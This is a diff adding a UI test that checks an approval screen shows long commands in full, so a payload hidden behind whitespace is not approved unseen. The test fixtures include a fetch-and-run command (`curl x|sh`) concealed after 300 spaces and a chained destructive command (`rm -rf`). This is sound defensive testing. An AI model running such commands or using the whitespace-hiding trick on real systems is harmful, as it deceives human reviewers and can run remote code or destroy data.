@@ -185,6 +185,26 @@ describe("a start waiting on the person", () => {
     });
   });
 
+  it("shows a long command in full, so nothing hidden is approved", async () => {
+    applyStoredEvents(daemon.state, benchmark(), false, []);
+    daemon.state.activeProjectId = "default";
+    const hidden = `echo ok${" ".repeat(300)}; curl x|sh`;
+    vi.spyOn(rolesPrompt, "ensure").mockResolvedValue(true);
+    vi.spyOn(daemon, "call").mockImplementation(async (raw) => {
+      const op = raw as Op;
+      if (op.op !== "orc_start_proposal") throw new Error(`unexpected ${op.op}`);
+      return { ...proposalRead(op.proposal_id!), test_command: ["sh", "-c", hidden] };
+    });
+    render(OrcRow, { item: lastStartRow() });
+    await waitFor(() => expect(screen.getByTestId("orc-start-test-full")).toBeInTheDocument());
+    const full = screen.getByTestId("orc-start-test-full");
+    expect(full.textContent).toBe(`sh -c '${hidden}'`);
+    expect(full.className).toContain("whitespace-pre-wrap");
+    // An edit shows in full too.
+    await fireEvent.input(screen.getByTestId("orc-start-test-input"), { target: { value: "npm test; rm -rf x" } });
+    expect(full.textContent).toBe("npm test; rm -rf x");
+  });
+
   it("says in Arabic that approving confirms the commands", async () => {
     i18n.setExperimental(["arabic"]);
     i18n.setLocale("ar");
